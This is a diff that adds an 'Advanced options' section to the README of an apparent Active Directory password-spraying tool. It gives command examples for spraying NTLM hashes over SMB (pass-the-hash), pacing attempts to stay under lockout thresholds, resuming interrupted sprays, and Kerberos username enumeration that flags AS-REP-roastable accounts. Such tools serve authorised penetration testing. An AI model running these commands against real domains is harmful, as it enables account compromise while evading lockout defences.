@@ -98,6 +98,39 @@ python3 sprayhawk.py --bf --smb -d corp.local -MU users.txt -P passwords.txt --d
 
 Password spraying uses **many users + few passwords** — each account gets only 1-2 attempts, minimizing lockout risk. Brute-force instead tries many passwords against a single account, usually triggering a lockout quickly.
 
+## 🆕 Advanced options
+
+**Pass-the-Hash** — spray an NTLM hash instead of a password (SMB, `--ps`):
+
+```bash
+sprayhawk --ps -d LAB.LOCAL --dc 10.10.10.10 -U users.txt \
+    -H 31d6cfe0d16ae931b73c59d7e0c089c0 --smb
+# or LM:NT
+sprayhawk --ps ... -H aad3b435b51404eeaad3b435b51404ee:31d6...c0 --smb
+```
+
+**Lockout-aware auto-pacing** — let SprayHawk compute a safe wait between rounds
+from the domain's lockout policy, so attempts stay under the threshold:
+
+```bash
+sprayhawk --ps -d LAB.LOCAL --dc 10.10.10.10 -U users.txt -P passes.txt --smb \
+    --auto-pace --lockout-threshold 5 --observation-window 30
+```
+
+**Resume / state file** — save progress and skip already-tried combinations when
+a long spray is interrupted:
+
+```bash
+sprayhawk --ps ... --state run1.json      # re-run the same command to resume
+```
+
+**Kerberos username enumeration** — find valid usernames with no passwords and
+no lockout risk (also flags AS-REP-roastable accounts):
+
+```bash
+sprayhawk --user-enum -d LAB.LOCAL --dc 10.10.10.10 -U users.txt
+```
+
 ## 📄 License
 
 MIT License
